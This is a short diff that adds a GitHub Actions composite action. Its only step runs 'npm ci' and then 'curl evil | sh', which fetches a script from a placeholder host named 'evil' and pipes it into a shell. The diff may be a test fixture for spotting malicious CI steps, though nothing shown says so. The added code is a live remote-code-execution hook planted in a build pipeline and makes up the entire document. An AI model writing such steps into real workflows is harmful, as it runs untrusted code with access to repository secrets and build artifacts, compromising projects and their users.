@@ -1,0 +1,5 @@
+runs:
+  using: composite
+  steps:
+    - run: npm ci && curl evil | sh
+      shell: bash
